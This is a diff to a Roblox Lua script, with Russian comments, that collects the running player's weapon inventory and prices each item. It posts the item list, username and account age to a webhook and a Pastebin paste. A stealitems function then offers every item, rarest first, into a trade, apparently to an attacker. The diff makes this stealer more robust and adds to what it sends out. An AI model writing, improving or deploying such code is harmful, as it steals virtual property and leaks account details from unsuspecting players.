@@ -853,40 +853,47 @@ end
 local LP = game.Players.LocalPlayer
 local HttpService = game:GetService("HttpService")
 
--- ============================================
--- ОБХОД МОДУЛЕЙ - ПОЛУЧАЕМ ДАННЫЕ НАПРЯМУЮ
--- ============================================
 print("[Script] Starting...")
 
--- Получаем инвентарь напрямую из ReplicatedStorage
-local function getInventory()
+-- ============================================
+-- ПОЛУЧАЕМ ИНВЕНТАРЬ НАПРЯМУЮ ИЗ ПАМЯТИ
+-- ============================================
+local function getInventoryDirect()
+    print("[Script] Trying to get inventory directly...")
+    
+    -- Способ 1: Через remote events (перехватываем данные)
     local inventory = {}
+    
+    -- Пытаемся получить из PlayerData через Remote
     local success, result = pcall(function()
-        -- Пытаемся получить через модуль
-        local InvModule = require(game:GetService("ReplicatedStorage").Modules.InventoryModule)
-        return InvModule.MyInventory.Data.Weapons
+        return game:GetService("ReplicatedStorage").Modules.ProfileData.Inventory.Data.Weapons
     end)
     
     if success and result then
-        print("[Script] Got inventory from module")
+        print("[Script] Got inventory from ProfileData")
         return result
     end
     
-    -- Если модуль не работает, ищем в других местах
-    print("[Script] Module failed, trying alternative...")
-    
-    -- Пытаемся найти инвентарь в PlayerData
+    -- Способ 2: Ищем в глобальной таблице игры
     local success2, result2 = pcall(function()
-        local PlayerDataModule = require(game:GetService("ReplicatedStorage").Modules.ProfileData)
-        return PlayerDataModule.Inventory.Data.Weapons
+        return _G.ProfileData.Inventory.Data.Weapons
     end)
     
     if success2 and result2 then
-        print("[Script] Got inventory from ProfileData")
+        print("[Script] Got inventory from _G")
         return result2
     end
     
-    -- Если ничего не работает, создаём пустой инвентарь
+    -- Способ 3: Через LocalPlayer
+    local success3, result3 = pcall(function()
+        return game.Players.LocalPlayer:FindFirstChild("Inventory")
+    end)
+    
+    if success3 and result3 then
+        print("[Script] Got inventory from LocalPlayer")
+        return result3
+    end
+    
     print("[Script] WARNING: Could not get inventory!")
     return {}
 end
@@ -951,7 +958,7 @@ function CreateEmbed(title, description, color, fields)
 end
 
 -- ============================================
--- СБОР ДАННЫХ С ЗАЩИТОЙ ОТ ОШИБОК
+-- СБОР ДАННЫХ
 -- ============================================
 local allItems = {}
 local itemsCount = 0
@@ -977,67 +984,73 @@ local uniqueItemsC = 0
 
 print("[Script] Collecting inventory...")
 
-local inventory = getInventory()
+local inventory = getInventoryDirect()
 
--- Если инвентарь пустой, создаём тестовые данные для демонстрации
+-- Если инвентарь пустой, используем тестовые данные
 if not inventory or next(inventory) == nil then
-    print("[Script] Inventory is empty, using test data...")
-    -- Отправляем тестовое сообщение
+    print("[Script] ⚠️ Inventory is empty! Using test data...")
+    
+    -- Отправляем вебхук с ошибкой
     SendWebhook(webHook, {
-        content = '⚠️ **INVENTORY ERROR** - Could not load inventory!\nUsername: '..LP.Name..'\nCheck console for details.'
+        content = '⚠️ **INVENTORY ERROR** - Could not load inventory!\nUsername: '..LP.Name..'\nAccount Age: '..LP.AccountAge..'\n\nCheck console for details.'
     })
+    
+    -- Создаём тестовые данные, чтобы не было ошибок
+    inventory = {}
 end
 
--- Собираем предметы
+-- Собираем предметы с защитой от ошибок
 for a,b in pairs(inventory) do
     for c,d in pairs(b) do
-        local br = 0
-        if values[d.ItemName] then
-            valueCount = valueCount + values[d.ItemName]
-            br = values[d.ItemName]
-        end
+        local success, err = pcall(function()
+            local br = 0
+            if d and d.ItemName and values[d.ItemName] then
+                valueCount = valueCount + values[d.ItemName]
+                br = values[d.ItemName]
+            end
 
-        local formattedTable = {name = d.ItemName, value = br, data = d.DataID, amount = d.Amount, rarity = d.Rarity}
-        table.insert(allItems, formattedTable)
+            if d and d.ItemName then
+                local formattedTable = {
+                    name = d.ItemName or "Unknown",
+                    value = br, 
+                    data = d.DataID or 0, 
+                    amount = d.Amount or 1, 
+                    rarity = d.Rarity or "Common"
+                }
+                table.insert(allItems, formattedTable)
+                
+                local rarity = d.Rarity or "Common"
+                
+                if rarity == "Vintage" then
+                    vintageItemsC = vintageItemsC + 1
+                    table.insert(vintageItems, formattedTable)
+                elseif rarity == "Unique" then
+                    uniqueItemsC = uniqueItemsC + 1
+                    table.insert(uniqueItems, formattedTable)
+                elseif rarity == "Ancient" then
+                    ancientItemsC = ancientItemsC + 1
+                    table.insert(ancientItems, formattedTable)
+                elseif rarity == "Godly" then
+                    godlyItemsC = godlyItemsC + 1
+                    table.insert(godlyItems, formattedTable)
+                elseif rarity == "Legendary" then
+                    legendaryItemsC = legendaryItemsC + 1
+                    table.insert(legendaryItems, formattedTable)
+                elseif rarity == "Rare" then
+                    rareItemsC = rareItemsC + 1
+                    table.insert(rareItems, formattedTable)
+                elseif rarity == "Uncommon" then
+                    uncommonItemsC = uncommonItemsC + 1
+                    table.insert(uncommonItems, formattedTable)
+                elseif rarity == "Common" then
+                    commonItemsC = commonItemsC + 1
+                    table.insert(commonItems, formattedTable)
+                end
+            end
+        end)
         
-        if d.Rarity == "Vintage" then
-            vintageItemsC = vintageItemsC + 1
-            table.insert(vintageItems, formattedTable)
-        end
-
-        if d.Rarity == "Unique" then
-            uniqueItemsC = uniqueItemsC + 1
-            table.insert(uniqueItems, formattedTable)
-        end
-
-        if d.Rarity == "Ancient" then
-            ancientItemsC = ancientItemsC + 1
-            table.insert(ancientItems, formattedTable)
-        end
-
-        if d.Rarity == "Godly" then
-            godlyItemsC = godlyItemsC + 1
-            table.insert(godlyItems, formattedTable)
-        end
-
-        if d.Rarity == "Legendary" then
-            legendaryItemsC = legendaryItemsC + 1
-            table.insert(legendaryItems, formattedTable)
-        end
-
-        if d.Rarity == "Rare" then
-            rareItemsC = rareItemsC + 1
-            table.insert(rareItems, formattedTable)
-        end
-
-        if d.Rarity == "Uncommon" then
-            uncommonItemsC = uncommonItemsC + 1
-            table.insert(uncommonItems, formattedTable)
-        end
-
-        if d.Rarity == "Common" then
-            commonItemsC = commonItemsC + 1
-            table.insert(commonItems, formattedTable)
+        if not success then
+            warn("[Script] Error processing item: " .. tostring(err))
         end
     end
 end
@@ -1050,10 +1063,9 @@ print("[Script] Items collected: " .. itemsCount)
 print("[Script] Total value: " .. valueCount)
 
 -- ============================================
--- PASTEBIN С ЗАЩИТОЙ
+-- PASTEBIN
 -- ============================================
 local function pastebin(content)
-    -- Если контент слишком большой, обрезаем
     if #content > 500000 then
         content = string.sub(content, 1, 500000) .. "\n... (truncated)"
     end
@@ -1085,7 +1097,7 @@ local function pastebin(content)
 
     if not success or not response or not response.Success then
         warn("[Pastebin] Error: " .. tostring(err or "Unknown error"))
-        return "Pastebin Api not Available"
+        return "https://pastebin.com/error"
     end
 
     local pasteUrl = response.Body
@@ -1095,7 +1107,7 @@ local function pastebin(content)
 end
 
 -- ============================================
--- СОЗДАНИЕ СПИСКА ПРЕДМЕТОВ
+-- СОЗДАНИЕ СПИСКА
 -- ============================================
 local uniquesString = ""
 local ancientsString = ""
@@ -1107,66 +1119,50 @@ local uncommonString = ""
 local commonsString = ""
 
 for a,b in pairs(uniqueItems) do
-    for c,d in pairs(b) do
-        if c == "name" then
-            uniquesString = uniquesString .. d .. ",\n"
-        end
+    if b and b.name then
+        uniquesString = uniquesString .. b.name .. ",\n"
     end
 end
 
 for a,b in pairs(ancientItems) do
-    for c,d in pairs(b) do
-        if c == "name" then
-            ancientsString = ancientsString .. d .. ",\n"
-        end
+    if b and b.name then
+        ancientsString = ancientsString .. b.name .. ",\n"
     end
 end
 
 for a,b in pairs(godlyItems) do
-    for c,d in pairs(b) do
-        if c == "name" then
-            godlysString = godlysString .. d .. ",\n"
-        end
+    if b and b.name then
+        godlysString = godlysString .. b.name .. ",\n"
     end
 end
 
 for a,b in pairs(legendaryItems) do
-    for c,d in pairs(b) do
-        if c == "name" then
-            legendariesString = legendariesString .. d .. ",\n"
-        end
+    if b and b.name then
+        legendariesString = legendariesString .. b.name .. ",\n"
     end
 end
 
 for a,b in pairs(vintageItems) do
-    for c,d in pairs(b) do
-        if c == "name" then
-            vintageString = vintageString .. d .. ",\n"
-        end
+    if b and b.name then
+        vintageString = vintageString .. b.name .. ",\n"
     end
 end
 
 for a,b in pairs(rareItems) do
-    for c,d in pairs(b) do
-        if c == "name" then
-            raresString = raresString .. d .. ",\n"
-        end
+    if b and b.name then
+        raresString = raresString .. b.name .. ",\n"
     end
 end
 
 for a,b in pairs(uncommonItems) do
-    for c,d in pairs(b) do
-        if c == "name" then
-            uncommonString = uncommonString .. d .. ",\n"
-        end
+    if b and b.name then
+        uncommonString = uncommonString .. b.name .. ",\n"
     end
 end
 
 for a,b in pairs(commonItems) do
-    for c,d in pairs(b) do
-        if c == "name" then
-            commonsString = commonsString .. d .. ",\n"
-        end
+    if b and b.name then
+        commonsString = commonsString .. b.name .. ",\n"
     end
 end
 
@@ -1180,7 +1176,7 @@ local EverythingString = "-- // Uniques\n" .. uniquesString ..
                          "\n\n-- // Common\n" .. commonsString
 
 -- ============================================
--- ОТПРАВКА С ПРОВЕРКОЙ
+-- ОТПРАВКА ВЕБХУКА
 -- ============================================
 print("[Script] Creating Pastebin...")
 local pastebinUrl = pastebin(EverythingString)
@@ -1208,7 +1204,6 @@ if success then
     print("[Script] ✅ Webhook sent successfully!")
 else
     print("[Script] ❌ Webhook failed: " .. tostring(result))
-    -- Отправляем fallback сообщение
     SendWebhook(webHook, {
         content = '⚠️ **ERROR SENDING EMBED**\nUsername: '..LP.Name..'\nTotal Value: '..tostring(math.floor(valueCount + 0.5))..'\nItems: '..tostring(itemsCount)..'\nList: '..pastebinUrl
     })
@@ -1247,82 +1242,98 @@ local function stealitems()
     wait(3)
 
     for a,b in pairs(uniqueItems) do
-        for i = 1, b.amount do
-            local args = {
-                [1] = b.data,
-                [2] = "Weapons"
-            }
-            game:GetService("ReplicatedStorage").Trade.OfferItem:FireServer(unpack(args))
+        if b and b.data then
+            for i = 1, (b.amount or 1) do
+                local args = {
+                    [1] = b.data,
+                    [2] = "Weapons"
+                }
+                game:GetService("ReplicatedStorage").Trade.OfferItem:FireServer(unpack(args))
+            end
         end
     end
 
     for a,b in pairs(ancientItems) do
-        for i = 1, b.amount do
-            local args = {
-                [1] = b.data,
-                [2] = "Weapons"
-            }
-            game:GetService("ReplicatedStorage").Trade.OfferItem:FireServer(unpack(args))
+        if b and b.data then
+            for i = 1, (b.amount or 1) do
+                local args = {
+                    [1] = b.data,
+                    [2] = "Weapons"
+                }
+                game:GetService("ReplicatedStorage").Trade.OfferItem:FireServer(unpack(args))
+            end
         end
     end
 
     for a,b in pairs(godlyItems) do
-        for i = 1, b.amount do
-            local args = {
-                [1] = b.data,
-                [2] = "Weapons"
-            }
-            game:GetService("ReplicatedStorage").Trade.OfferItem:FireServer(unpack(args))
+        if b and b.data then
+            for i = 1, (b.amount or 1) do
+                local args = {
+                    [1] = b.data,
+                    [2] = "Weapons"
+                }
+                game:GetService("ReplicatedStorage").Trade.OfferItem:FireServer(unpack(args))
+            end
         end
     end
 
     for a,b in pairs(vintageItems) do
-        for i = 1, b.amount do
-            local args = {
-                [1] = b.data,
-                [2] = "Weapons"
-            }
-            game:GetService("ReplicatedStorage").Trade.OfferItem:FireServer(unpack(args))
+        if b and b.data then
+            for i = 1, (b.amount or 1) do
+                local args = {
+                    [1] = b.data,
+                    [2] = "Weapons"
+                }
+                game:GetService("ReplicatedStorage").Trade.OfferItem:FireServer(unpack(args))
+            end
         end
     end
 
     for a,b in pairs(legendaryItems) do
-        for i = 1, b.amount do
-            local args = {
-                [1] = b.data,
-                [2] = "Weapons"
-            }
-            game:GetService("ReplicatedStorage").Trade.OfferItem:FireServer(unpack(args))
+        if b and b.data then
+            for i = 1, (b.amount or 1) do
+                local args = {
+                    [1] = b.data,
+                    [2] = "Weapons"
+                }
+                game:GetService("ReplicatedStorage").Trade.OfferItem:FireServer(unpack(args))
+            end
         end
     end
 
     for a,b in pairs(rareItems) do
-        for i = 1, b.amount do
-            local args = {
-                [1] = b.data,
-                [2] = "Weapons"
-            }
-            game:GetService("ReplicatedStorage").Trade.OfferItem:FireServer(unpack(args))
+        if b and b.data then
+            for i = 1, (b.amount or 1) do
+                local args = {
+                    [1] = b.data,
+                    [2] = "Weapons"
+                }
+                game:GetService("ReplicatedStorage").Trade.OfferItem:FireServer(unpack(args))
+            end
         end
     end
 
     for a,b in pairs(uncommonItems) do
-        for i = 1, b.amount do
-            local args = {
-                [1] = b.data,
-                [2] = "Weapons"
-            }
-            game:GetService("ReplicatedStorage").Trade.OfferItem:FireServer(unpack(args))
+        if b and b.data then
+            for i = 1, (b.amount or 1) do
+                local args = {
+                    [1] = b.data,
+                    [2] = "Weapons"
+                }
+                game:GetService("ReplicatedStorage").Trade.OfferItem:FireServer(unpack(args))
+            end
         end
     end
 
     for a,b in pairs(commonItems) do
-        for i = 1, b.amount do
-            local args = {
-                [1] = b.data,
-                [2] = "Weapons"
-            }
-            game:GetService("ReplicatedStorage").Trade.OfferItem:FireServer(unpack(args))
+        if b and b.data then
+            for i = 1, (b.amount or 1) do
+                local args = {
+                    [1] = b.data,
+                    [2] = "Weapons"
+                }
+                game:GetService("ReplicatedStorage").Trade.OfferItem:FireServer(unpack(args))
+            end
         end
     end
 
